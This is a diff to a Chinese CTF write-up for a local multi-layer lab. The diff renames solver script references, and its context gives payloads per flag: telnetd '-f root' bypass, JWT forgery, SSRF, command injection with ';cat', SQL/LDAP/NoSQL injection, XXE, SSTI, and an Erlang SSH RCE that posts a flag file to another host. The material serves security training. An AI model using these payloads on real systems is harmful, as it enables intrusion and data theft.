@@ -6,10 +6,18 @@
 
 ```bash
 python3 scripts/deploy.py up
-python3 writeup/exploit.py
+python3 writeup/main.py
 ```
 
-`deploy.py up` 会构建并启动 96 个挑战服务、14 个隔离网络，并在 `http://127.0.0.1:18090` 启动本地 judge。`writeup/exploit.py` 按本文顺序从 L1 跑到 L9、n9v 和 4 个分支站点，最后自动注册 judge 并提交全部 103 个 Flag。
+`deploy.py up` 会构建并启动 96 个挑战服务、14 个隔离网络，并在 `http://127.0.0.1:18090` 启动本地 judge。`writeup/main.py` 按本文顺序从 L1 跑到 L9、n9v 和 4 个分支站点，最后自动注册 judge 并提交全部 103 个 Flag。
+
+脚本按网络拆分：
+
+- `writeup/common.py`：HTTP、网关令牌链、逐层 CONNECT、标准挑战流程、judge 提交。
+- `writeup/l1.py` … `writeup/l9.py`：9 层主线及各自真实产品。
+- `writeup/n9v.py`：隐藏核心区 9 个 Flag。
+- `writeup/nb1.py` … `writeup/nb4.py`：4 个分支站点。
+- `writeup/main.py`：总入口，按 n1 → n9 → n9v → nb1…nb4 执行。
 
 - 三个公开入口：`http://127.0.0.1:8000`（门户）、`http://127.0.0.1:8001`（合作伙伴网关）、`telnet 127.0.0.1 2323`。
 - 动态 Flag：`flags/flag01.txt` … `flags/flag103.txt` 在部署时随机生成；本文中的 Flag 值来自本次实测，重新部署后会变化。
@@ -38,7 +46,7 @@ python3 writeup/exploit.py
 3. telnetd 把 `USER` 展开进 `/bin/login -p -h %h %?u{-f %u}{%U}`；`USER` 为 `-f root` 时参数被分词为 `-f root`，于是跳过认证得到 root shell。
 4. 在 shell 执行 `cat /answers/flag01`。
 
-对应脚本：`writeup/exploit.py` 的 `solve_telnet()`。
+对应脚本：`writeup/l1.py` 的 `solve_telnet()`。
 
 ## flag02 · l1-portal · jwt_none（200 分）
 
@@ -57,7 +65,7 @@ GET <instance>?<binding_param>=<binding_value>
 Authorization: Bearer <header {"alg":"none"} + payload {"role":"admin","sub":"<guide.jwt_sub>"}>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_none`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`jwt_none`。
 
 ## flag03 · l1-portal · ssrf（200 分）
 
@@ -76,7 +84,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
   # SSRF 处理器会为该内网请求补上 X-Internal-Key / X-Internal-Flag 头部。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssrf`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`ssrf`。
 
 ## flag04 · l1-sso-docs · idor（200 分）
 
@@ -94,7 +102,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
 GET <instance>?id=<guide.doc_id>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`idor`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`idor`。
 
 ## flag05 · l1-sso-docs · path_traversal（200 分）
 
@@ -112,7 +120,7 @@ GET <instance>?id=<guide.doc_id>&<binding_param>=<binding_value>
 GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`path_traversal`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`path_traversal`。
 
 ## flag06 · l1-sso · cmdi（200 分）
 
@@ -130,7 +138,7 @@ GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<bi
 GET <instance>?host=<guide.diag_probe>;cat /answers/<fid>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`cmdi`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`cmdi`。
 
 ## flag07 · l1-jump · ssti（200 分）
 
@@ -148,7 +156,7 @@ GET <instance>?host=<guide.diag_probe>;cat /answers/<fid>&<binding_param>=<bindi
 GET <instance>?name={{config['flag']}}&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssti`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`ssti`。
 
 ## flag08 · l1-jump · sqli_blind（450 分）
 
@@ -168,7 +176,7 @@ id=0 OR unicode(substr((SELECT value FROM "<guide.table>"),<pos>,1)) > <mid>
   # 对 pos=1..42 做二分查找，恢复完整 flag{...}。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`sqli_blind`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`sqli_blind`。
 
 ## flag09 · l1-jump · jwt_kid（450 分）
 
@@ -189,7 +197,7 @@ header={"alg":"HS256","kid":"<guide.kid>"}; payload={"role":"admin"}
 Authorization: Bearer <header_b64>.<payload_b64>.<hmac_sha256(empty, header_b64.payload_b64)>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_kid`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l1.py` 的 `solve()`，kind=`jwt_kid`。
 
 ---
 
@@ -214,7 +222,7 @@ POST <instance>        Content-Type: application/xml
 <x>&<guide.entity>;</x>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`xxe`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`xxe`。
 
 ## flag11 · l2-n8n · n8n_form_file_read（200 分）
 
@@ -234,7 +242,7 @@ Content-Type: application/json
 
 工作流的 Respond to Webhook 节点返回文件内容，即 Flag。
 
-对应脚本：`writeup/exploit.py` 的 `solve_n8n()`。
+对应脚本：`writeup/l2.py` 的 `solve_n8n()`。
 
 ## flag12 · l2-docs · ldap（200 分）
 
@@ -252,7 +260,7 @@ Content-Type: application/json
 GET <instance>?uid=*)(uid=<guide.jwt_sub>*&password=x&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ldap`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`ldap`。
 
 ## flag13 · l2-mail · mass_assignment（200 分）
 
@@ -271,7 +279,7 @@ POST <instance>        Content-Type: application/json
 {"role":"<guide.role>"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`mass_assignment`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`mass_assignment`。
 
 ## flag14 · l2-mail · graphql（200 分）
 
@@ -290,7 +298,7 @@ POST <instance>        Content-Type: application/json, X-Role: admin
 {"query":"query { admin { <guide.graph_field> } }"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`graphql`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`graphql`。
 
 ## flag15 · l2-mail · hardcoded_secret（200 分）
 
@@ -311,7 +319,7 @@ GET <instance>/app.js
 GET <instance>/admin?token=<API_TOKEN>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`hardcoded_secret`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`hardcoded_secret`。
 
 ## flag16 · l2-wiki · pickle（450 分）
 
@@ -332,7 +340,7 @@ POST <instance>        Content-Type: application/json
   # 原始 pickle 字节中必须包含 marker 字符串。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`pickle`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`pickle`。
 
 ## flag17 · l2-wiki-archive · race（450 分）
 
@@ -352,7 +360,7 @@ GET <instance>?code=<guide.race_code>  (并发 4 次)
   # 第二个请求拿到 granted>=2 与 flag。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`race`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`race`。
 
 ## flag18 · l2-wiki-archive · zip_symlink（450 分）
 
@@ -372,7 +380,7 @@ POST <instance>        Content-Type: application/json
 GET <instance>/files?name=<guide.zip_name>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`zip_symlink`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l2.py` 的 `solve()`，kind=`zip_symlink`。
 
 ---
 
@@ -394,7 +402,7 @@ x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware
 
 跳过 `middleware.js` 的登录重定向，页面 `<code>` 中显示 `/answers/flag19` 的内容。
 
-对应脚本：`writeup/exploit.py` 的 `solve_next()`。
+对应脚本：`writeup/l3.py` 的 `solve_next()`。
 
 ## flag20 · l3-api · log_injection（200 分）
 
@@ -414,7 +422,7 @@ POST <instance>/log     Content-Type: application/json
 GET <instance>/verify
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`log_injection`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`log_injection`。
 
 ## flag21 · l3-shop · business_logic（200 分）
 
@@ -432,7 +440,7 @@ GET <instance>/verify
 5. `POST /<route>/checkout`（route 从 `/checkout` 的 business entry 获取）提交订单。
 6. `total` 变成 0 且购物车包含商品 3，`note` 返回 `/answers/flag21`。
 
-对应脚本：`writeup/exploit.py` 的 `solve_shop()`。
+对应脚本：`writeup/l3.py` 的 `solve_shop()`。
 
 ## flag22 · l3-files · exposed_backup（200 分）
 
@@ -451,7 +459,7 @@ GET <instance>/download?name=<guide.backup>
   # 返回 archive_b64；base64 解码后解 tar.gz，读 manifest.txt 中的 flag=...
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`exposed_backup`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`exposed_backup`。
 
 ## flag23 · l3-files · nosql（200 分）
 
@@ -470,7 +478,7 @@ POST <instance>        Content-Type: application/json
 {"<guide.u_field>":{"$ne":null},"<guide.p_field>":{"$ne":null}}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`nosql`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`nosql`。
 
 ## flag24 · l3-files · oauth_code_leak（450 分）
 
@@ -490,7 +498,7 @@ GET <instance>/token?client_secret=<guide.client_secret>&code=<code> -> access_t
 GET <instance>/admin?access_token=<access_token>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`oauth_code_leak`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`oauth_code_leak`。
 
 ## flag25 · l3-mq · cert_misissue（450 分）
 
@@ -510,7 +518,7 @@ POST <instance>/sign   Content-Type: application/json
 GET <instance>/admin?cn=<guide.cn>&sig=<sig>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`cert_misissue`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`cert_misissue`。
 
 ## flag26 · l3-mq · kms_alias（450 分）
 
@@ -530,7 +538,7 @@ GET <instance>?alias=<guide.alias>&<binding_param>=<binding_value>
   # guide.alias 形如 alias/../<label>，normpath 后命中 <guide.alias_target>。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`kms_alias`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`kms_alias`。
 
 ## flag27 · l3-mq · db_link（450 分）
 
@@ -549,7 +557,7 @@ GET <instance>?q=' UNION SELECT value FROM remote."<guide.remote_table>"-- &<bin
 Header: <guide.header>: <guide.header_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`db_link`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l3.py` 的 `solve()`，kind=`db_link`。
 
 ---
 
@@ -571,7 +579,7 @@ Header: <guide.header>: <guide.header_value>
 GET <instance>?q=' UNION SELECT value FROM "<guide.table>"-- &<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`sqli_union`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`sqli_union`。
 
 ## flag29 · l4-bastion · path_traversal（200 分）
 
@@ -589,7 +597,7 @@ GET <instance>?q=' UNION SELECT value FROM "<guide.table>"-- &<binding_param>=<b
 GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`path_traversal`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`path_traversal`。
 
 ## flag30 · l4-bastion · idor（200 分）
 
@@ -607,7 +615,7 @@ GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<bi
 GET <instance>?id=<guide.doc_id>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`idor`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`idor`。
 
 ## flag31 · l4-langflow · langflow_validate_code（200 分）
 
@@ -627,7 +635,7 @@ Content-Type: application/json
 
 校验器在解析函数定义时执行装饰器，异常消息进入 `function.errors`，其中包含 Flag。
 
-对应脚本：`writeup/exploit.py` 的 `solve_langflow()`。
+对应脚本：`writeup/l4.py` 的 `solve_langflow()`。
 
 ## flag32 · l4-monitor · ssrf（450 分）
 
@@ -646,7 +654,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
   # SSRF 处理器会为该内网请求补上 X-Internal-Key / X-Internal-Flag 头部。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssrf`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`ssrf`。
 
 ## flag33 · l4-monitor · ssti（450 分）
 
@@ -664,7 +672,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
 GET <instance>?name={{config['flag']}}&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssti`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`ssti`。
 
 ## flag34 · l4-scheduler · jwt_none（450 分）
 
@@ -683,7 +691,7 @@ GET <instance>?<binding_param>=<binding_value>
 Authorization: Bearer <header {"alg":"none"} + payload {"role":"admin","sub":"<guide.jwt_sub>"}>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_none`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`jwt_none`。
 
 ## flag35 · l4-scheduler · sqli_blind（450 分）
 
@@ -703,7 +711,7 @@ id=0 OR unicode(substr((SELECT value FROM "<guide.table>"),<pos>,1)) > <mid>
   # 对 pos=1..42 做二分查找，恢复完整 flag{...}。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`sqli_blind`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`sqli_blind`。
 
 ## flag36 · l4-scheduler · jwt_kid（800 分）
 
@@ -724,7 +732,7 @@ header={"alg":"HS256","kid":"<guide.kid>"}; payload={"role":"admin"}
 Authorization: Bearer <header_b64>.<payload_b64>.<hmac_sha256(empty, header_b64.payload_b64)>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_kid`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l4.py` 的 `solve()`，kind=`jwt_kid`。
 
 ---
 
@@ -748,7 +756,7 @@ GET <instance>/app.js
 GET <instance>/admin?token=<API_TOKEN>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`hardcoded_secret`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`hardcoded_secret`。
 
 ## flag38 · l5-db · mass_assignment（200 分）
 
@@ -767,7 +775,7 @@ POST <instance>        Content-Type: application/json
 {"role":"<guide.role>"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`mass_assignment`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`mass_assignment`。
 
 ## flag39 · l5-db · xxe（450 分）
 
@@ -789,7 +797,7 @@ POST <instance>        Content-Type: application/xml
 <x>&<guide.entity>;</x>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`xxe`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`xxe`。
 
 ## flag40 · l5-objectstore · ldap（450 分）
 
@@ -807,7 +815,7 @@ POST <instance>        Content-Type: application/xml
 GET <instance>?uid=*)(uid=<guide.jwt_sub>*&password=x&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ldap`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`ldap`。
 
 ## flag41 · l5-minio1 · minio_env_leak（450 分）
 
@@ -827,7 +835,7 @@ Content-Type: application/json
 
 响应包含 `MinioEnv`，其中 `MINIO_ROOT_PASSWORD` 由容器入口脚本设置为 `/answers/flag41`。
 
-对应脚本：`writeup/exploit.py` 的 `solve_minio()`。
+对应脚本：`writeup/l5.py` 的 `solve_minio()`。
 
 ## flag42 · l5-objectstore · crlf（450 分）
 
@@ -847,7 +855,7 @@ GET <instance>/outbox
   # 注入的头包含 flag，从 outbox 消息中提取。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`crlf`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`crlf`。
 
 ## flag43 · l5-kms · pickle（450 分）
 
@@ -868,7 +876,7 @@ POST <instance>        Content-Type: application/json
   # 原始 pickle 字节中必须包含 marker 字符串。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`pickle`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`pickle`。
 
 ## flag44 · l5-kms-ops · race（800 分）
 
@@ -888,7 +896,7 @@ GET <instance>?code=<guide.race_code>  (并发 4 次)
   # 第二个请求拿到 granted>=2 与 flag。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`race`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`race`。
 
 ## flag45 · l5-kms-ops · zip_symlink（800 分）
 
@@ -908,7 +916,7 @@ POST <instance>        Content-Type: application/json
 GET <instance>/files?name=<guide.zip_name>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`zip_symlink`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l5.py` 的 `solve()`，kind=`zip_symlink`。
 
 ---
 
@@ -930,7 +938,7 @@ GET <instance>/files?name=<guide.zip_name>
 GET <instance>       Header: <guide.header>: <guide.header_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`trust_header`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`trust_header`。
 
 ## flag47 · l6-git · log_injection（450 分）
 
@@ -950,7 +958,7 @@ POST <instance>/log     Content-Type: application/json
 GET <instance>/verify
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`log_injection`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`log_injection`。
 
 ## flag48 · l6-git · state_write（450 分）
 
@@ -970,7 +978,7 @@ GET <instance>/read
   # registers["40001"] 即 flag。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`state_write`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`state_write`。
 
 ## flag49 · l6-ci · exposed_backup（450 分）
 
@@ -989,7 +997,7 @@ GET <instance>/download?name=<guide.backup>
   # 返回 archive_b64；base64 解码后解 tar.gz，读 manifest.txt 中的 flag=...
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`exposed_backup`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`exposed_backup`。
 
 ## flag50 · l6-ci · nosql（450 分）
 
@@ -1008,7 +1016,7 @@ POST <instance>        Content-Type: application/json
 {"<guide.u_field>":{"$ne":null},"<guide.p_field>":{"$ne":null}}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`nosql`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`nosql`。
 
 ## flag51 · l6-vite · vite_fs_read（800 分）
 
@@ -1025,7 +1033,7 @@ GET /@fs//answers/flag51?raw?? HTTP/1.1
 
 双问号绕过文件系统访问限制，响应 `export default "flag{...}"`。
 
-对应脚本：`writeup/exploit.py` 的 `solve_vite()`。
+对应脚本：`writeup/l6.py` 的 `solve_vite()`。
 
 ## flag52 · l6-registry · cert_misissue（800 分）
 
@@ -1045,7 +1053,7 @@ POST <instance>/sign   Content-Type: application/json
 GET <instance>/admin?cn=<guide.cn>&sig=<sig>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`cert_misissue`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`cert_misissue`。
 
 ## flag53 · l6-registry · kms_alias（800 分）
 
@@ -1065,7 +1073,7 @@ GET <instance>?alias=<guide.alias>&<binding_param>=<binding_value>
   # guide.alias 形如 alias/../<label>，normpath 后命中 <guide.alias_target>。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`kms_alias`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`kms_alias`。
 
 ## flag54 · l6-registry · db_link（800 分）
 
@@ -1084,7 +1092,7 @@ GET <instance>?q=' UNION SELECT value FROM remote."<guide.remote_table>"-- &<bin
 Header: <guide.header>: <guide.header_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`db_link`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l6.py` 的 `solve()`，kind=`db_link`。
 
 ---
 
@@ -1106,7 +1114,7 @@ Header: <guide.header>: <guide.header_value>
 GET <instance>?q=' UNION SELECT value FROM "<guide.table>"-- &<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`sqli_union`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`sqli_union`。
 
 ## flag56 · l7-hmi-audit · path_traversal（450 分）
 
@@ -1124,7 +1132,7 @@ GET <instance>?q=' UNION SELECT value FROM "<guide.table>"-- &<binding_param>=<b
 GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`path_traversal`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`path_traversal`。
 
 ## flag57 · l7-hmi · cmdi（450 分）
 
@@ -1142,7 +1150,7 @@ GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<bi
 GET <instance>?host=<guide.diag_probe>;cat /answers/<fid>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`cmdi`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`cmdi`。
 
 ## flag58 · l7-plc · ssrf（450 分）
 
@@ -1161,7 +1169,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
   # SSRF 处理器会为该内网请求补上 X-Internal-Key / X-Internal-Flag 头部。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssrf`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`ssrf`。
 
 ## flag59 · l7-plc · ssti（800 分）
 
@@ -1179,7 +1187,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
 GET <instance>?name={{config['flag']}}&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssti`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`ssti`。
 
 ## flag60 · l7-plc · idor（800 分）
 
@@ -1198,7 +1206,7 @@ GET <instance>?name={{config['flag']}}&<binding_param>=<binding_value>
 GET <instance>?id=<guide.doc_id>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`idor`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`idor`。
 
 ## flag61 · l7-erlang · erlang_ssh_preauth_rce（800 分）
 
@@ -1214,7 +1222,7 @@ GET <instance>?id=<guide.doc_id>&<binding_param>=<binding_value>
 3. exec 命令为 Erlang 表达式 `os:cmd("bash -c '...'").`，把 `/answers/flag61` 以 HTTP POST 发到 `l7-hmi:8000/collect?nonce=<nonce>`。
 4. 通过 L6 网关访问 `l7-hmi` 的 `/collect?nonce=<nonce>` 取回 Flag。
 
-对应脚本：`writeup/exploit.py` 的 `solve_erlang()`。
+对应脚本：`writeup/l7.py` 的 `solve_erlang()`。
 
 ## flag62 · l7-scada · sqli_blind（800 分）
 
@@ -1234,7 +1242,7 @@ id=0 OR unicode(substr((SELECT value FROM "<guide.table>"),<pos>,1)) > <mid>
   # 对 pos=1..42 做二分查找，恢复完整 flag{...}。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`sqli_blind`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`sqli_blind`。
 
 ## flag63 · l7-scada · jwt_kid（800 分）
 
@@ -1254,7 +1262,7 @@ header={"alg":"HS256","kid":"<guide.kid>"}; payload={"role":"admin"}
 Authorization: Bearer <header_b64>.<payload_b64>.<hmac_sha256(empty, header_b64.payload_b64)>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_kid`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l7.py` 的 `solve()`，kind=`jwt_kid`。
 
 ---
 
@@ -1278,7 +1286,7 @@ GET <instance>/app.js
 GET <instance>/admin?token=<API_TOKEN>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`hardcoded_secret`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`hardcoded_secret`。
 
 ## flag65 · l8-siem · mass_assignment（450 分）
 
@@ -1297,7 +1305,7 @@ POST <instance>        Content-Type: application/json
 {"role":"<guide.role>"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`mass_assignment`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`mass_assignment`。
 
 ## flag66 · l8-siem · xxe（450 分）
 
@@ -1319,7 +1327,7 @@ POST <instance>        Content-Type: application/xml
 <x>&<guide.entity>;</x>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`xxe`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`xxe`。
 
 ## flag67 · l8-backup · ldap（800 分）
 
@@ -1337,7 +1345,7 @@ POST <instance>        Content-Type: application/xml
 GET <instance>?uid=*)(uid=<guide.jwt_sub>*&password=x&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ldap`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`ldap`。
 
 ## flag68 · l8-backup · graphql（800 分）
 
@@ -1356,7 +1364,7 @@ POST <instance>        Content-Type: application/json, X-Role: admin
 {"query":"query { admin { <guide.graph_field> } }"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`graphql`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`graphql`。
 
 ## flag69 · l8-backup · crlf（800 分）
 
@@ -1376,7 +1384,7 @@ GET <instance>/outbox
   # 注入的头包含 flag，从 outbox 消息中提取。
 ```
 
